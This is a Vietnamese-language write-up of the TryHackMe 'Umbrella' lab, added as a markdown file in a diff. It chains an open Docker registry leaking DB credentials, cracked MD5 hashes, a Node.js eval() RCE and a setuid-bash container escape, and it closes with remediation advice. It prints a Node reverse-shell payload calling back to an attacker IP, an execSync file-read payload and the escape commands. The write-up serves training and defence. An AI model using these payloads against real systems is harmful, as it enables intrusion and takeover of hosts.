@@ -1,0 +1,213 @@
+---
+title: 'Umbrella'
+description: 'Một Docker registry mở làm lộ credential DB; hash MD5 trong MySQL crack ra một đăng nhập SSH, một eval() của Node.js cho RCE root trong container, và một volume mount từ host cùng setuid bash thoát ra root trên host.'
+date: 2026-07-30
+platform: tryhackme
+room: 'Umbrella'
+roomUrl: 'https://tryhackme.com/room/umbrella'
+difficulty: medium
+tags:
+  - 'docker'
+  - 'mysql'
+  - 'md5'
+  - 'password-cracking'
+  - 'ssh'
+  - 'rce'
+  - 'container-escape'
+  - 'privesc'
+  - 'linux'
+  - 'javascript'
+vulnClasses:
+  - 'cleartext database credentials'
+  - 'weak cryptographic hash'
+  - 'password reuse'
+  - 'insecure command execution'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Umbrella — Docker Registry Mở, Một Node eval() RCE, Và Container Escape Qua Volume Chia Sẻ**
+
+_Một walkthrough cho phòng boot2root "Umbrella" trên TryHackMe. Một Docker registry bị phơi bày trao cho ta metadata build của image ứng dụng, làm lộ mật khẩu root của database. MySQL cho ra các hash MD5 crack được thành một đăng nhập SSH; ứng dụng time-tracking Node.js đưa đầu vào người dùng thẳng vào_ _`eval()`_ _cho RCE với quyền root bên trong container; và một thư mục host được mount vào container cho phép ta thả một_ _`bash`_ _setuid để lấy root trên host._
+
+> Flag, mật khẩu crack/lộ, và IP máy tấn công đều được che. Umbrella là phòng luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu huấn luyện được phép. Giá trị flag hiển thị dưới dạng `THM{<redacted>}`; nửa plaintext của bất kỳ credential nào đều được giữ kín.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+**Docker registry mở** trên 5000 → `/v2/_catalog` → kéo **manifest** của `umbrella/timetracking`, mà env build làm lộ `DB_USER=root` / `DB_PASS=<redacted>` → kết nối **MySQL** (3306), dump bảng `users` gồm **hash MD5**, crack chúng → một mật khẩu dùng lại đăng nhập được qua **SSH** với `claire-r` (**user.txt**) → route `/time` của app trong container chạy `eval(request.body.time)` → **Node RCE** cho shell với quyền **root bên trong container** → thư mục host `~/timeTracker-src/logs` được **mount vào container** → với quyền container-root, `cp /bin/bash` vào `/logs` chia sẻ và `chmod +s` → trên host, `claire-r` chạy `./bash -p` → **root** (**root.txt**).
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu
+3306/tcp open  mysql   MySQL 5.7.40
+5000/tcp open  http    Docker Registry (API: 2.0)
+8080/tcp open  http    Node.js (Express middleware)   # http-title: Login
+```
+
+### **Bước 1 — Loot Docker registry mở**
+
+Một registry bị phơi bày trả lời các lời gọi API không xác thực. Liệt kê repository, tag, rồi kéo manifest của image:
+
+```text
+curl http://$IP:5000/v2/_catalog
+# {"repositories":["umbrella/timetracking"]}
+
+curl http://$IP:5000/v2/umbrella/timetracking/tags/list
+# {"name":"umbrella/timetracking","tags":["latest"]}
+
+curl http://$IP:5000/v2/umbrella/timetracking/manifests/latest
+```
+
+Lịch sử `v1Compatibility` của manifest nhúng các biến môi trường lúc build của container — bao gồm mật khẩu root của database:
+
+```text
+"Env":[ ... "DB_USER=root","DB_PASS=<redacted>","DB_DATABASE=timetracking", ... ]
+```
+
+<Callout type="insight">
+
+Một Docker image không phải nơi cất giữ bí mật. Mọi `ENV` nướng vào một layer đều đọc được bởi bất kỳ ai chạm tới registry (hoặc `docker pull`/`history` image). Bí mật phải nằm trong config runtime hoặc một vault, không bao giờ trong image.
+
+</Callout>
+
+### **Bước 2 — MySQL: dump và crack hash**
+
+Credential root bị lộ đăng nhập thẳng vào MySQL:
+
+```text
+mysql -h $IP -u root -p'<redacted>' --ssl=0
+MySQL> use timetracking;
+MySQL> select user,pass from users;
+# claire-r | 2ac9cb7dc02b3c0083eb70898e549b63 | ...
+# chris-r  | 0d107d09f5bbe40cade3de5c71e9e9b7 | ...
+# jill-v   | d5c0607301ad5d5c1528962a83992ac8 | ...
+# barry-b  | 4a04890400b5d7bac101baace5d7e994 | ...
+```
+
+`hash-identifier` nhận diện là MD5; chúng crack ngay lập tức với `rockyou`:
+
+```text
+claire-r:<redacted>
+chris-r:<redacted>
+jill-v:<redacted>
+barry-b:<redacted>
+```
+
+### **Bước 3 — SSH với claire-r (user flag)**
+
+Một trong các mật khẩu crack được dùng lại cho SSH:
+
+```text
+ssh claire-r@$IP
+claire-r@umbrella:~$ cat user.txt
+# THM{<redacted>}
+```
+
+Home của `claire-r` chứa `timeTracker-src/` — mã nguồn của app Node trên 8080, cùng `docker-compose.yml` của nó.
+
+### **Bước 4 — Node.js eval() RCE bên trong container**
+
+`app.js` chạy body POST của `/time` qua `eval()`:
+
+```text
+app.post('/time', function(request, response) {
+    let timeCalc = parseInt(eval(request.body.time));   // user input -> eval()
+    ...
+});
+```
+
+Đầu vào người dùng vào `eval()` là thực thi mã trực tiếp. Một phép chứng minh nhanh đọc một file:
+
+```text
+time=arguments[1].end(require('child_process').execSync('cat /etc/passwd'))
+```
+
+Sau đó một payload reverse-shell Node thả một shell — chạy với quyền **root bên trong container**:
+
+```text
+time=(function(){var net=require('net'),cp=require('child_process'),sh=cp.spawn('sh',[]);var c=new net.Socket();c.connect(4445,'$ATTACKER_IP',function(){c.pipe(sh.stdin);sh.stdout.pipe(c);sh.stderr.pipe(c);});return /a/;})();
+```
+
+```text
+nc -lvnp 4445
+# connect from 10.x.x.x -> root (trong container)
+```
+
+### **Bước 5 — Container escape qua volume chia sẻ lên root host**
+
+`docker-compose.yml` mount một thư mục host vào container:
+
+```text
+app:
+  volumes:
+    - ./logs:/logs      # host ~/timeTracker-src/logs  <->  container /logs
+```
+
+`/logs` đó là cùng một inode ở cả hai phía. Với quyền **root bên trong container**, ta copy `bash` vào đó và đặt bit setuid; file sau đó thuộc sở hữu root và có setuid trên cả **host**:
+
+```text
+# bên trong container (root):
+cp /bin/bash /logs/bash
+chmod +s /logs/bash
+```
+
+<Callout type="insight">
+
+Container chạy bằng root và chia sẻ một volume ghi được với host. Một binary setuid-root được ghi từ container giữ nguyên quyền sở hữu root và bit setuid trên filesystem của host — nên một user host quyền thấp có thể chạy nó với `-p` và giữ euid của root. Root-trong-container + một mount ghi được chia sẻ = root trên host.
+
+</Callout>
+
+Quay lại phiên SSH trên host với `claire-r`, chạy nó với `-p` để giữ đặc quyền:
+
+```text
+claire-r@umbrella:~/timeTracker-src/logs$ ./bash -p
+bash-5.1# id -> uid=1001(claire-r) euid=0(root)
+bash-5.1# cat /root/root.txt
+# THM{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Nghiêm trọng — chiếm toàn bộ host (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* Chuỗi từ xa và kết thúc ở root trên host:
+
+- Một **Docker registry không xác thực** tiết lộ **credential database** nướng vào image.
+- Credential đó + **lưu mật khẩu yếu (MD5)** cho ra các đăng nhập crack được, và **dùng lại mật khẩu** biến một trong số đó thành truy cập SSH.
+- `eval()` trên đầu vào người dùng là **thực thi mã từ xa** với quyền root bên trong container.
+- Một **volume mount từ host ghi được** cộng với **container chạy root** nâng container-root lên **host root**.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Đừng phơi registry, và giữ bí mật ngoài image.** Yêu cầu auth trên registry; truyền bí mật lúc runtime (Docker secrets / env inject khi deploy), không bao giờ nướng vào layer. Xoay (rotate) `DB_PASS` đã lộ.
+2. **Không bao giờ** **`eval()`** **đầu vào người dùng.** Parse khoảng thời gian bằng một parser thực; nếu cần tính toán, dùng một evaluator an toàn không có quyền truy cập `require`.
+3. **Hash mật khẩu bằng bcrypt/argon2** và cấm dùng lại giữa app và SSH.
+4. **Harden container.** Chạy dưới user non-root, drop capability, và tránh mount thư mục host ghi được; nếu bắt buộc phải mount, đặt read-only và đừng bao giờ để container chạy bằng root.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Registry mở là kho credential.** `/v2/_catalog` → manifest là con đường đáng tin để lấy bí mật nướng sẵn.
+- **`eval()`** **là RCE.** Bất kỳ đầu vào người dùng nào chạm tới nó là thua trắng cho tiến trình.
+- **Root-trong-container không phải cách ly.** Với một mount ghi được chia sẻ, container-root dễ dàng thành host-root qua một binary setuid.
+- **Least privilege ở mọi tầng** — auth registry, hash mật khẩu, container non-root, mount read-only — mỗi thứ đều đã có thể chặn đứt chuỗi này.
+
+Cảm ơn bạn đã đọc. Umbrella là một bài học gọn về vệ sinh container: một image rò rỉ, một `eval()`, và một volume mount cẩu thả biến một registry bị phơi bày thành root trên host.
